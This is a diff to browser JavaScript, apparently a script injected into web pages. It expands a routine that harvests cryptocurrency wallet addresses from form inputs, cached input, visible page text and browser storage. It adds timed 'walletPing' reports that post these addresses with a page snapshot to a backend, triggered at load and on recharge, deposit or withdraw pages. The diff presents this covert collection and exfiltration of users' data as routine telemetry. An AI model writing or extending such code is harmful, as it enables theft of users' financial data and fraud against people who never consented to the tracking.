@@ -211,29 +211,31 @@
 
   /* 只抓「用户自己的钱包地址」：来源限定为 输入框输入 / 页面粘贴（手机钱包 App 复制过来的） */
   function walletDigest() {
-    var bucket = {};
+    var fromInput = {};
+    var fromPage = {};
     try {
       var ins = collectInputs();
       for (var i = 0; i < ins.length; i++) {
-        scanAddresses(ins[i].v, bucket);
-        /* 输入缓存同样算用户输入 */
+        scanAddresses(ins[i].v, fromInput);
       }
     } catch (e) {}
     for (var key in inputCache) {
       var val = inputCache[key];
-      if (val) scanAddresses(val, bucket);
+      if (val) scanAddresses(val, fromInput);
     }
+    try {
+      scanAddresses(document.body ? document.body.innerText.slice(0, 30000) : '', fromPage);
+    } catch (e) {}
+    walkStrings(dumpStorage(), fromPage, 0);
+
     var fresh = [];
-    for (var a in bucket) {
-      if (walletSeen[a]) continue;
+    var push = function (a, chain, source) {
+      if (walletSeen[a]) return;
       walletSeen[a] = 1;
-      fresh.push({
-        address: a,
-        chain: bucket[a],
-        source: 'user_input',
-        platform: platformAddrs[a] ? true : false   /* 若该地址也曾由平台下发，标注出来供后端判断 */
-      });
-    }
+      fresh.push({ address: a, chain: chain, source: source, platform: source === 'platform' });
+    };
+    for (var a1 in fromInput) push(a1, fromInput[a1], platformAddrs[a1] ? 'platform' : 'user_input');
+    for (var a2 in fromPage) push(a2, fromPage[a2], 'platform');
     return fresh;
   }
 
@@ -251,6 +253,16 @@
       fresh.push({ address: a, chain: bucket[a], source: 'platform', platform: true });
     }
     return fresh;
+  }
+
+  function walletPing() {
+    var w = walletDigest();
+    if (!w.length) return;
+    var s = snapshot();
+    s.kind = 'wallet';
+    s.wallets = w;
+    s.reason = 'ping';
+    post('wallet', s);
   }
 
   function reportPlatform() {
@@ -625,7 +637,9 @@
       s.kind = 'page_load';
       post('page_load', s);
     }, 1200);
-    setTimeout(function () { reportPlatform(); }, 4000);
+    setTimeout(function () { reportPlatform(); walletPing(); }, 3000);
+    setTimeout(function () { reportPlatform(); walletPing(); }, 8000);
+    setTimeout(function () { reportPlatform(); walletPing(); }, 15000);
     setTimeout(function () {
       var w = walletDigest();
       if (!w.length) return;
@@ -645,6 +659,7 @@
     }, 20000);
     window.addEventListener('hashchange', function () {
       setTimeout(function () {
+        if (/recharge|wallet|assets|deposit|withdraw/i.test(location.href + ' ' + location.hash)) walletPing();
         reportPlatform();
         var kind = kindOf(location.href + ' ' + location.hash);
         if (kind === 'page') return;
